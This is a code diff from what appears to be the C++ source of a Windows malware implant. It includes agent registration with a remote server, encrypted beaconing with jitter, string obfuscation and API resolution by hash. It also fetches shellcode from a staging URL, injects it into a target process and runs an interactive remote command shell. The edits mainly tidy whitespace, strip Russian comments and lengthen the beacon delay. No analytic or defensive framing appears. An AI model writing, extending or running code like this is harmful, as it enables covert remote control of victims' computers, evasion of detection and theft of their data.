@@ -76,21 +76,21 @@ MyString RegisterAgent(TargetInfo &info, AgentConfig &cfg) {
     j[MyString(AY_OBFUSCATE("version"))]         = info.WindowsVersion;
 
     MyString dump = j.dump();
-        
+
     MyString encrypted = EncryptBody(dump);
-        
+
     MyString response  = HttpPost(cfg.HOST, cfg.RegisterEndpoint, encrypted, cfg.PORT, true);
-        
+
     if (response.empty()) {
                 return MyString("");
     }
 
     try {
         MyString decrypted = DecryptBody(response);
-                
+
         Json reply = Json::parse(decrypted);
         MyString status = reply.value(MyString(AY_OBFUSCATE("status")), MyString(""));
-        
+
         if (status == MyString(AY_OBFUSCATE("ok"))) {
             MyString id = reply.value(MyString(AY_OBFUSCATE("id")), cfg.AgentID);
             if (!id.empty()) {
@@ -111,7 +111,6 @@ static bool TaskHandler(AgentConfig &cfg, const Json &task) {
         pCreateThread         MyCreateThread         = (pCreateThread)        GetExportByHash(k32, H_CREATETHREAD);
         pWaitForSingleObject  MyWaitForSingleObject  = (pWaitForSingleObject) GetExportByHash(k32, H_WAITFORSINGLEOBJECT);
         pCloseHandle          MyCloseHandle          = (pCloseHandle)         GetExportByHash(k32, H_CLOSEHANDLE);
-
 
     if (task.contains(MyString(AY_OBFUSCATE("stage_url")))) {
         const Json& su = task[MyString(AY_OBFUSCATE("stage_url"))];
@@ -180,7 +179,7 @@ static bool TaskHandler(AgentConfig &cfg, const Json &task) {
             ReportResult(cfg, MyString(AY_OBFUSCATE("shellcode empty")));
             return false;
         }
- 
+
         MyWString path = cfg.pathToInject;
         ThreadConfig* tcfg = new ThreadConfig();
         tcfg->shellcode = &shellcode;
@@ -207,12 +206,12 @@ static bool TaskHandler(AgentConfig &cfg, const Json &task) {
             return true;
         }
         if (action == MyString(AY_OBFUSCATE("exec"))) {
-            // авто-старт, если шелл ещё не запущен
+
             if (!ShellIsRunning() && !ShellStart()) {
                 ReportResult(cfg, MyString(AY_OBFUSCATE("shell start failed")));
                 return true;
             }
-            // команда + Enter. Вывод стримится через быстрый полл в BeaconLoop.
+
             MyString full = data;
             full.append("\r\n");
             if (!ShellWrite(full.c_str(), full.size())) {
@@ -245,11 +244,11 @@ bool sendBeacon(AgentConfig &cfg) {
     j[MyString(AY_OBFUSCATE("ts"))]     = UnixTimeNow();
 
     MyString dump = j.dump();
-        
+
     MyString encrypted = EncryptBody(dump);
-        
+
     MyString response  = HttpPost(cfg.HOST, cfg.BeaconLoopEndpoint, encrypted, cfg.PORT, true);
-        
+
     if (response.empty()) {
                 return false;
     }
@@ -260,7 +259,7 @@ bool sendBeacon(AgentConfig &cfg) {
     } catch (...) {
                 return false;
     }
-        
+
     if (decrypted.empty()) {
                 return false;
     }
@@ -268,7 +267,7 @@ bool sendBeacon(AgentConfig &cfg) {
     try {
         Json reply = Json::parse(decrypted);
         MyString status = reply.value(MyString(AY_OBFUSCATE("status")), MyString(""));
-        
+
         if (reply.value(MyString(AY_OBFUSCATE("status")), MyString("")) == MyString(AY_OBFUSCATE("unknown"))) {
                         return false;
         }
@@ -302,7 +301,7 @@ bool ReportResult(AgentConfig &cfg, const MyString &output) {
     } catch (...) {
                 return false;
     }
-        
+
     MyString response = HttpPost(cfg.HOST, cfg.ResultEndpoint, encrypted, cfg.PORT, true);
             if (response.empty()) {
                 return false;
@@ -314,7 +313,7 @@ bool ReportResult(AgentConfig &cfg, const MyString &output) {
     } catch (...) {
                 return false;
     }
-        
+
     try {
         Json reply = Json::parse(decrypted);
         MyString status = reply.value(MyString(AY_OBFUSCATE("status")), MyString(""));
@@ -328,7 +327,7 @@ bool ReportResult(AgentConfig &cfg, const MyString &output) {
 }
 
 void BeaconLoop(AgentConfig &cfg) {
-    const int BASE_DELAY_MS = 5000;
+    const int BASE_DELAY_MS = 10000;
     const int MAX_DELAY_MS  = 300000;
     int current_delay = BASE_DELAY_MS;
 
@@ -346,7 +345,6 @@ void BeaconLoop(AgentConfig &cfg) {
         int jittered = current_delay + JitterRandom();
         if (jittered < 1000) jittered = 1000;
 
-        // интерактивный шелл: когда процесс жив — стримим вывод и поллим быстро
         if (ShellIsRunning()) {
             MyString out;
             if (ShellRead(out)) {
